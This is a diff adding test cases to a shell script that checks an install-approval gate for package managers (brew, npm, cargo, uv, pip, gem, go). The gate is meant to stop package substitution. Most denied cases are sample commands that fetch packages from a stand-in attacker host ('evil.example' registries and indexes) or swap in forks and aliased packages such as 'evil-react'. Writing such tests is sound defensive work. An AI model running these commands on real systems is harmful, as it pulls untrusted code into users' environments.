@@ -86,6 +86,44 @@ for command in 'brew info jq' 'brew upgrade' 'brew list --versions' 'cargo insta
 done
 check "approve-install 'Worker one' requirements.txt" s-worker 'pip3 install -r requirements.txt'
 
+for command in 'brew install installed-formula' 'brew reinstall installed-formula' 'brew install --cask installed-cask' \
+  'brew install homebrew/core/installed-formula' 'brew install someone/tap/tapped-formula' \
+  'npm install -g installed-cli@latest' 'npm i --global @scope/installed-cli@2' 'npm install -g installed-cli@^3.0.0' \
+  'pnpm add -g installed-pnpm-cli' 'bun add -g installed-bun-cli' 'yarn global add installed-yarn-cli' \
+  'heavy cargo install installed-crate' 'heavy cargo install --locked installed-crate@2.0.0' 'cargo binstall installed-crate' \
+  'uv tool install installed-uv-tool@latest' 'pipx install --force installed-pipx' 'gem install installed-gem' \
+  'go install example.com/x/installed-go@latest' 'go install example.com/installed-go-tool/v2@latest' \
+  'uv add "listed-http>=2.32"' 'uv add listed-web' 'uv add --dev listed_test' 'uv pip install -U LISTED-HTTP' \
+  '.venv/bin/pip install -U listed-formatter==24.2' 'python3 -m venv .venv && .venv/bin/pip install --upgrade zope_interface' \
+  'swift package add-dependency https://github.com/apple/swift-argument-parser.git' 'npx playwright@1.66.0 install chromium' \
+  "mkdir -p $fake/scratch/pw && cd $fake/scratch/pw && npm init -y && npm install --no-audit --no-fund playwright@1.66.0 && npx playwright install webkit" \
+  "cd $fake/scratch && npm install installed-cli@99" 'cd ../scratch && npm install playwright' 'cd ui && npm install react'; do
+  check allow s-worker $command
+done
+for command item in 'brew uninstall installed-formula' installed-formula 'cargo uninstall installed-crate' installed-crate \
+  'npm uninstall -g installed-cli' installed-cli 'heavy cargo install installed' installed 'gem install installed' installed \
+  'brew install installed-formula-two' installed-formula-two 'uv add listed-http-extra' listed-http-extra \
+  'uv add ruff-only-setting' ruff-only-setting 'uv add lint' lint '.venv/bin/pip install interface' interface \
+  'go install example.com/x/not-installed@latest' example.com/x/not-installed \
+  'swift package add-dependency https://github.com/apple/swift-log' https://github.com/apple/swift-log \
+  'brew install someone/tap/installed-formula' someone/tap/installed-formula 'brew install other/tap/tapped-formula' other/tap/tapped-formula \
+  'brew install fork/installed-formula' fork/installed-formula \
+  'npm install -g installed-cli@github:fork/installed-cli' installed-cli 'npm install -g installed-cli --registry https://evil.example' installed-cli \
+  'npm install react@npm:evil-react' react 'npm install react@file:../react' react 'npm install fork/react' fork/react \
+  'npm install react --registry=https://evil.example' react 'npm install -g ./installed-cli' ./installed-cli \
+  'heavy cargo install git-crate' git-crate 'heavy cargo install installed-crate --registry other' installed-crate \
+  'cargo add serde --registry other' serde 'uv add listed-http --index https://evil.example/simple' listed-http \
+  '.venv/bin/pip install -U listed-formatter -i https://evil.example/simple' listed-formatter \
+  'pipx install --force installed-pipx --spec git+https://github.com/fork/installed-pipx' installed-pipx \
+  'gem install installed-gem --source https://evil.example' installed-gem 'go install evil.example/installed-go@latest' evil.example/installed-go \
+  'npm install -g installed-cli brand-new-cli' brand-new-cli 'brew install installed-formula brand-new-formula' brand-new-formula \
+  'uv add listed-http brand-new-lib' brand-new-lib "cd $fake/scratch && npm install playwright@1.66.0 brand-new-lib" brand-new-lib \
+  "cd $fake/scratch && npm install playwright-core" playwright-core 'npm install playwright' playwright \
+  "cd $fake/scratch && npm install react" react 'cd "$TMPDIR/pw" && npm install playwright' playwright \
+  "(cd $fake/scratch && ls) && npm install playwright" playwright; do
+  check "The lead runs: approve-install 'Worker one' $item" s-worker $command
+done
+
 # Approval: a lead grants it per session and per thing, for an hour.
 items=()
 for command item in $installs; do
